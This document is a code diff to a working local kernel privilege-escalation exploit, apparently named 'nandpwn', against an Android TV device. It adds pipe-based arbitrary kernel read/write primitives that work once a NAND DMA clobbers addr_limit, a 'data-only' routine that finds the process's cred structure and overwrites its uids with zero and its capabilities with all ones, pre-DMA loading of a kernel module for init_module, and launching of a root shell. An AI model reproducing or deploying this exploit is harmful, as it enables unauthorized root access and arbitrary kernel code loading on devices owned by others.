@@ -38,6 +38,12 @@ _prepare_kernel_cred prepare_kernel_cred;
 
 int fds[2];
 
+/* Module read buffer. Lives in .bss so it's always mapped and avoids
+ * putting 256 KiB on the main thread stack. Populated BEFORE the DMA
+ * when -m is passed; post-DMA code never touches NAND to fetch it. */
+static char g_ko_buf[262144];
+static int g_ko_total = 0;
+
 /* Forward declarations */
 int fake_sys(int sys, int arg1, int arg2, int arg3);
 int clobber(unsigned long addr, unsigned int pageno);
@@ -114,12 +120,47 @@ static void trace_mark(const char *s, int len)
 }
 
 /* Write a string using only int 0x80 (safe after clobber).
- * fsync(1) after every write so redirected output reaches disk
- * before the next syscall can hit corrupted kernel state. */
+ * No fsync: the only path where it had any effect was stdout on
+ * /data (NAND) right after we reprogrammed the NAND controller,
+ * which was itself the hazard the fsync was trying to paper over. */
 static void safe_write(const char *s, int len)
 {
 	fake_sys(__NR_write, 1, (int)s, len);
-	fake_sys(__NR_fsync, 1, 0, 0);
+}
+
+/* Pipe-based arbitrary kernel read/write. Works only while
+ * thread_info.addr_limit is KERNEL_DS (0xFFFFFFFF), i.e. between the
+ * NAND DMA clobber and the explicit USER_DS restore in data_only_root.
+ *
+ * Write side: sys_write(fds[1], buf, n) copies from `buf` into the
+ * pipe's internal page. With buf = a kernel address, that is a read
+ * of kernel memory.
+ * Read side:  sys_read(fds[0], buf, n) copies from the pipe into `buf`.
+ * With buf = a kernel address, that is a write to kernel memory.
+ *
+ * All via int 0x80: no SYSENTER, no kernel-side code we injected. */
+static int kread_n(unsigned long kaddr, void *ubuf, int n)
+{
+	int w = fake_sys(__NR_write, fds[1], (int)kaddr, n);
+	if (w != n) return w;
+	return fake_sys(__NR_read, fds[0], (int)ubuf, n);
+}
+
+static int kwrite_n(unsigned long kaddr, const void *ubuf, int n)
+{
+	int w = fake_sys(__NR_write, fds[1], (int)ubuf, n);
+	if (w != n) return w;
+	return fake_sys(__NR_read, fds[0], (int)kaddr, n);
+}
+
+/* 8-char lowercase hex, no prefix, no nul */
+static void u32_to_hex(unsigned long v, char *buf)
+{
+	int i;
+	for (i = 0; i < 8; i++) {
+		int nib = (v >> ((7 - i) * 4)) & 0xf;
+		buf[i] = nib < 10 ? ('0' + nib) : ('a' + nib - 10);
+	}
 }
 
 int getprivs(unsigned long kstack, unsigned long vdso)
@@ -162,11 +203,195 @@ int getprivs(unsigned long kstack, unsigned long vdso)
 
 }
 
+/* Data-only privilege escalation.
+ *
+ * Replaces the restart_block/getroot path. Does NOT call any user-mapped
+ * function in ring 0 and does NOT consult restart_block or sysenter_return.
+ * Uses the pipe primitive end-to-end.
+ *
+ * Also does NOT write to /data (or anywhere on the filesystem): any NAND
+ * write post-DMA kills the box, even from an exec'd clean root process
+ * (parent-session bench, 2026-12-24). The only sinks this function uses
+ * are the pipe primitive (anonymous, in-RAM) and safe_write() to stdout
+ * (the caller is expected to point stdout at adb or another non-NAND fd).
+ *
+ * Preconditions:
+ *   - thread_info.addr_limit at kstack+24 is 0xFFFFFFFF (DMA clobbered it)
+ *   - pipe fds[] open
+ *   - shell uid is 2000 (Android AID_SHELL on Google TV)
+ *
+ * Steps:
+ *   1. kread 4 bytes at kstack+0 -> task_struct* (thread_info.task is
+ *      untouched; DMA started at kstack+24).
+ *   2. kread 0x500 bytes starting at task -> dump.
+ *   3. Scan dump for a kernel-heap pointer P (0x80000000..0xbfffffff)
+ *      such that *(P+0) is a plausible refcount (1..0x10000) AND
+ *      *(P+4) == 2000 (uid) AND *(P+20) == 2000 (euid). P = &current->cred
+ *      (or &current->real_cred — they usually point at the same cred).
+ *   4. kwrite 68 bytes at cred+4:
+ *        off  0..31 : zeros (uid/gid/suid/sgid/euid/egid/fsuid/fsgid)
+ *        off 32..35 : zero (securebits)
+ *        off 36..67 : 0xFF (cap_inheritable/permitted/effective/bset, 8 B each)
+ *   5. kwrite do_no_restart_syscall at kstack+28, zero 32 B after it.
+ *      A later restart_syscall returns -EINTR instead of faulting on 0xFF.
+ *      (Skipped if the symbol didn't resolve — box-survival only matters
+ *      if init_module happens to leave a restartable syscall pending.)
+ *   6. kwrite vdso_restore at kstack+60 -> sysenter_return back to vdso.
+ *   7. LAST: kwrite 0x80000000 at kstack+24 -> addr_limit back to USER_DS.
+ *      The access_ok check on the read-side destination is evaluated with
+ *      the still-KERNEL_DS addr_limit before the copy lands the new value,
+ *      so this write succeeds and then the primitive stops working.
+ */
+static int data_only_root(unsigned long kstack, unsigned long vdso_restore,
+			  unsigned long do_no_restart)
+{
+	unsigned long task = 0;
+	unsigned char tbuf[0x500];
+	int r, i;
+	char hex[8];
+	unsigned long cred = 0;
+
+	/* 1. Read task pointer. Print the primitive's returns and the raw
+	 * value BEFORE the range check so a failure here is diagnosable. */
+	{
+		int w = fake_sys(__NR_write, fds[1], (int)kstack, 4);
+		int rd = fake_sys(__NR_read, fds[0], (int)&task, 4);
+		char dbuf[8];
+		safe_write("[D] D: kread kstack w=", 22);
+		u32_to_hex((unsigned long)w, dbuf);
+		safe_write(dbuf, 8);
+		safe_write(" r=", 3);
+		u32_to_hex((unsigned long)rd, dbuf);
+		safe_write(dbuf, 8);
+		safe_write(" task=0x", 8);
+		u32_to_hex(task, dbuf);
+		safe_write(dbuf, 8);
+		safe_write("\n", 1);
+		r = (w == 4 && rd == 4) ? 4 : (rd < 0 ? rd : (w < 0 ? w : 0));
+	}
+	if (r != 4 || task < 0x80000000UL || task >= 0xc0000000UL) {
+		safe_write("[-] D: bad task ptr (see kread line above)\n", 43);
+		return -1;
+	}
+
+	/* 2. Dump task_struct */
+	r = kread_n(task, tbuf, sizeof(tbuf));
+	if (r != (int)sizeof(tbuf)) {
+		safe_write("[-] D: task dump failed\n", 24);
+		return -1;
+	}
+
+	/* 3. Find cred pointer. Skip the first 8 bytes (state, stack) which
+	 * never hold a cred pointer. 4-byte aligned scan. */
+	for (i = 8; i < (int)(sizeof(tbuf) - 4); i += 4) {
+		unsigned long cand;
+		memcpy(&cand, tbuf + i, 4);
+		if (cand < 0x80000000UL || cand >= 0xc0000000UL) continue;
+		unsigned long ref, uid, euid;
+		if (kread_n(cand + 0, &ref, 4) != 4) continue;
+		if (ref == 0 || ref > 0x10000) continue;
+		if (kread_n(cand + 4, &uid, 4) != 4) continue;
+		if (uid != 2000) continue;
+		if (kread_n(cand + 20, &euid, 4) != 4) continue;
+		if (euid != 2000) continue;
+		cred = cand;
+		safe_write("[D] D: cred=0x", 14);
+		u32_to_hex(cred, hex);
+		safe_write(hex, 8);
+		safe_write(" @ task+0x", 10);
+		u32_to_hex((unsigned long)i, hex);
+		safe_write(hex + 4, 4);
+		safe_write("\n", 1);
+		break;
+	}
+	if (!cred) {
+		safe_write("[-] D: cred not found\n", 22);
+		return -1;
+	}
+
+	/* 4. Zero uids/securebits, max caps */
+	{
+		unsigned char payload[68];
+		memset(payload, 0, 36);
+		memset(payload + 36, 0xff, 32);
+		if (kwrite_n(cred + 4, payload, 68) != 68) {
+			safe_write("[-] D: cred write failed\n", 25);
+			return -1;
+		}
+	}
+
+	/* 5. Sanitize restart_block only if we have a target */
+	if (do_no_restart) {
+		unsigned long rbuf[9];
+		memset(rbuf, 0, sizeof(rbuf));
+		rbuf[0] = do_no_restart;
+		if (kwrite_n(kstack + 28, rbuf, 36) != 36) {
+			safe_write("[-] D: restart_block restore failed\n", 36);
+			/* not fatal */
+		}
+	}
+
+	/* 6. Restore sysenter_return at kstack+60 */
+	{
+		unsigned long ser = vdso_restore;
+		if (kwrite_n(kstack + 60, &ser, 4) != 4) {
+			safe_write("[-] D: sysenter_return restore failed\n", 38);
+		}
+	}
+
+	/* 7. LAST: restore addr_limit = USER_DS */
+	{
+		unsigned long user_ds = 0x80000000UL;
+		if (kwrite_n(kstack + 24, &user_ds, 4) != 4) {
+			safe_write("[-] D: addr_limit restore failed\n", 33);
+			/* continue — we still have creds, int 0x80 still works */
+		}
+	}
+
+	safe_write("[+] D: data-only root done\n", 27);
+	return 0;
+}
+
 int main(int argc, char * argv[])
 {
 
 	int ret, i;
 	unsigned long phys, kstack, vdso;
+	unsigned long do_no_restart = 0;
+
+	/* Flag parse. All flags must come before any -m or sh-c arg.
+	 *   -D         : data-only cred route (vs. restart_block/getroot)
+	 *   -P PATHS   : comma-separated list of files to pre-cache (open+
+	 *                read into page cache) BEFORE the DMA, so post-DMA
+	 *                reads of them don't touch the NAND controller. */
+	int data_only = 0;
+	int arg_start = 1;
+	char *preload_paths = 0;
+	while (argc > arg_start && argv[arg_start][0] == '-'
+	       && argv[arg_start][1] != 'm' && argv[arg_start][1] != 0) {
+		if (argv[arg_start][1] == 'D' && argv[arg_start][2] == 0) {
+			data_only = 1;
+			arg_start++;
+		} else if (argv[arg_start][1] == 'P' && argv[arg_start][2] == 0
+			   && argc > arg_start + 1) {
+			preload_paths = argv[arg_start + 1];
+			arg_start += 2;
+		} else {
+			break;
+		}
+	}
+	printf("[D] data_only=%d preload=%s\n",
+	       data_only, preload_paths ? preload_paths : "(none)");
+	fflush(stdout);
+
+	/* Note -m path/params now so we can read the .ko BEFORE the DMA. */
+	char *ko_path = 0;
+	char *ko_params = "";
+	if (argc > arg_start + 1 && argv[arg_start][0] == '-'
+	    && argv[arg_start][1] == 'm') {
+		ko_path = argv[arg_start + 1];
+		ko_params = (argc > arg_start + 2) ? argv[arg_start + 2] : "";
+	}
 
 	/* Lock all pages in RAM so demand-paging never hits NAND
 	 * during the exploit. Then wait for boot activity to settle. */
@@ -210,6 +435,10 @@ int main(int argc, char * argv[])
 	fflush(stdout);
 	prepare_kernel_cred = (_prepare_kernel_cred)get_kernel_addr("prepare_kernel_cred");
 	fflush(stdout);
+	if (data_only) {
+		do_no_restart = get_kernel_addr("do_no_restart_syscall");
+		fflush(stdout);
+	}
 
 	/* Read vdso base from /proc/self/auxv (AT_SYSINFO_EHDR=33).
 	 * Avoids fgets demand-paging crash from /proc/self/maps. */
@@ -266,22 +495,86 @@ int main(int argc, char * argv[])
 	printf("[*] Clobbering physical address %lx\n", phys);
 	fflush(stdout);
 
+	/* Pre-read the .ko into g_ko_buf BEFORE the DMA. Post-DMA NAND
+	 * reads crash the box (the NAND controller state is undefined
+	 * after our DMA), and init_module(2) takes a userspace pointer,
+	 * so it doesn't matter where the bytes came from — only that
+	 * they're in RAM by the time we need them. */
+	if (ko_path) {
+		int kofd = open(ko_path, O_RDONLY);
+		if (kofd < 0) {
+			printf("[-] pre-DMA open %s failed, errno=%d\n",
+			       ko_path, errno);
+			fflush(stdout);
+			return -1;
+		}
+		int n;
+		do {
+			n = read(kofd, g_ko_buf + g_ko_total,
+				 (int)sizeof(g_ko_buf) - g_ko_total);
+			if (n > 0) g_ko_total += n;
+		} while (n > 0 && g_ko_total < (int)sizeof(g_ko_buf));
+		close(kofd);
+		printf("[D] pre-DMA read %d bytes of %s\n", g_ko_total, ko_path);
+		fflush(stdout);
+		if (g_ko_total <= 0) {
+			printf("[-] empty .ko\n"); fflush(stdout);
+			return -1;
+		}
+	}
+
+	/* Pre-cache -P paths. Walk each path, open+read it fully, close.
+	 * Discards the data — we just want pages and dentries hot. Any
+	 * errors are non-fatal (best-effort warming). */
+	if (preload_paths) {
+		char tmp[4096];
+		int pi = 0, len = 0;
+		while (preload_paths[len]) len++;
+		while (pi < len) {
+			int start = pi;
+			while (pi < len && preload_paths[pi] != ',') pi++;
+			int plen = pi - start;
+			if (plen > 0 && plen < (int)sizeof(tmp)) {
+				memcpy(tmp, preload_paths + start, plen);
+				tmp[plen] = 0;
+				int pfd = open(tmp, O_RDONLY);
+				if (pfd >= 0) {
+					char waste[4096];
+					int nb = 0, nn;
+					while ((nn = read(pfd, waste, sizeof(waste))) > 0)
+						nb += nn;
+					close(pfd);
+					printf("[D] pre-cached %d bytes from %s\n", nb, tmp);
+				} else {
+					printf("[-] pre-cache open %s errno=%d\n", tmp, errno);
+				}
+				fflush(stdout);
+			}
+			if (pi < len) pi++;  /* skip the comma */
+		}
+	}
+
 	/* Allocate pipe BEFORE clobber (musl functions use SYSENTER
 	 * which dies after clobber corrupts sysenter_return) */
 	pipe(fds);
 
 	/* Trace gated on NANDPWN_TRACE=1. Without it, zero extra
-	 * post-DMA syscalls — identical to b946e21 behavior. */
+	 * post-DMA syscalls — identical to b946e21 behavior.
+	 *
+	 * HAZARD: parent-session bench evidence (2026-12-24) shows that
+	 * ANY write to /data post-DMA kills the box, even from an exec'd
+	 * clean root process. Setting NANDPWN_TRACE=1 therefore drives
+	 * the box toward a wedge for diagnostic value. Do not enable on
+	 * a run you need to survive. O_SYNC removed (was: 0x1000) because
+	 * forcing NAND flushes on every trace_mark was the fastest killer. */
 	{
 		char *tv = getenv("NANDPWN_TRACE");
 		if (tv && tv[0] == '1') {
 			trace_enabled = 1;
 			trace_fd = open("/data/local/tmp/nandpwn_trace.log",
-					O_WRONLY | O_CREAT | O_TRUNC | O_SYNC, 0644);
-			if (trace_fd >= 0) {
+					O_WRONLY | O_CREAT | O_TRUNC, 0644);
+			if (trace_fd >= 0)
 				write(trace_fd, "pre_dma\n", 8);
-				fsync(trace_fd);
-			}
 		}
 	}
 
@@ -314,12 +607,20 @@ int main(int argc, char * argv[])
 		}
 	}
 
-	trace_mark("getprivs_enter\n", 15);
-
-	/* Get root */
-	ret = getprivs(kstack, vdso);
-
-	trace_mark("getprivs_done\n", 14);
+	/* Get root. Default path uses restart_block + getroot (ring-0
+	 * execution of user-mapped code). -D takes the data-only route:
+	 * writes cred fields directly via the pipe primitive, then restores
+	 * addr_limit/sysenter_return so later syscalls (sys_init_module, sh)
+	 * see a sane thread_info. */
+	if (data_only) {
+		trace_mark("data_only_enter\n", 16);
+		ret = data_only_root(kstack, vdso, do_no_restart);
+		trace_mark("data_only_done\n", 15);
+	} else {
+		trace_mark("getprivs_enter\n", 15);
+		ret = getprivs(kstack, vdso);
+		trace_mark("getprivs_done\n", 14);
+	}
 
 	/* Check uid via int 0x80 */
 	int uid = fake_sys(__NR_getuid32, 0, 0, 0);
@@ -374,57 +675,33 @@ int main(int argc, char * argv[])
 		}
 
 		/* -m /path/to.ko [params]: load module via init_module(2)
-		 * directly, bypassing Android's toolbox insmod which does
-		 * its own userspace capability/uid checks.
-		 *
-		 * Minimal syscalls only: open .ko, read, init_module.
-		 * Every extra syscall risks hitting corrupted kernel state. */
-		if (argc > 2 && argv[1][0] == '-' && argv[1][1] == 'm') {
-			char *ko_path = argv[2];
-			char *ko_params = (argc > 3) ? argv[3] : "";
+		 * directly. The .ko has already been read into g_ko_buf
+		 * BEFORE the DMA (see pre-read block above) so nothing
+		 * post-DMA touches the NAND controller. */
+		if (ko_path) {
 			int ko_len = 0;
 			while (ko_path[ko_len]) ko_len++;
 
-			char ko_buf[262144];
-
-			trace_mark("module_open\n", 12);
 			safe_write("[*] loading module: ", 20);
 			safe_write(ko_path, ko_len);
 			safe_write("\n", 1);
 
-			int kofd = fake_sys(__NR_open, (int)ko_path, 0, 0);
-			if (kofd < 0) {
-				trace_mark("module_open_FAIL\n", 17);
-				safe_write("[-] open .ko failed\n", 20);
-				fake_sys(__NR_exit, 1, 0, 0);
-			}
-
-			trace_mark("module_reading\n", 15);
-			int total = 0, n;
-			do {
-				n = fake_sys(__NR_read, kofd,
-					     (int)(ko_buf + total),
-					     262144 - total);
-				if (n > 0) total += n;
-			} while (n > 0 && total < 262144);
-			fake_sys(__NR_close, kofd, 0, 0);
-
 			{
 				char nb[32];
-				int ni = 0, t = total;
+				int ni = 0, t = g_ko_total;
 				if (t == 0) { nb[ni++] = '0'; }
 				else {
 					char tmp[16]; int ti = 0;
 					while (t > 0) { tmp[ti++] = '0' + t % 10; t /= 10; }
 					while (ti > 0) nb[ni++] = tmp[--ti];
 				}
-				safe_write("[*] read ", 9);
+				safe_write("[*] pre-read ", 13);
 				safe_write(nb, ni);
 				safe_write(" bytes\n", 7);
 			}
 
 			trace_mark("init_module_calling\n", 20);
-			int mr = fake_sys(128, (int)ko_buf, total, (int)ko_params);
+			int mr = fake_sys(128, (int)g_ko_buf, g_ko_total, (int)ko_params);
 			trace_mark("init_module_returned=", 21);
 			{
 				char rb[16]; int ri = 0;
@@ -472,10 +749,10 @@ int main(int argc, char * argv[])
 			char *sh = "/system/bin/sh";
 			char *argvp[4];
 			char *envp[] = { (char *)0 };
-			if (argc > 1) {
+			if (argc > arg_start) {
 				argvp[0] = sh;
 				argvp[1] = "-c";
-				argvp[2] = argv[1];
+				argvp[2] = argv[arg_start];
 				argvp[3] = (char *)0;
 			} else {
 				argvp[0] = sh;
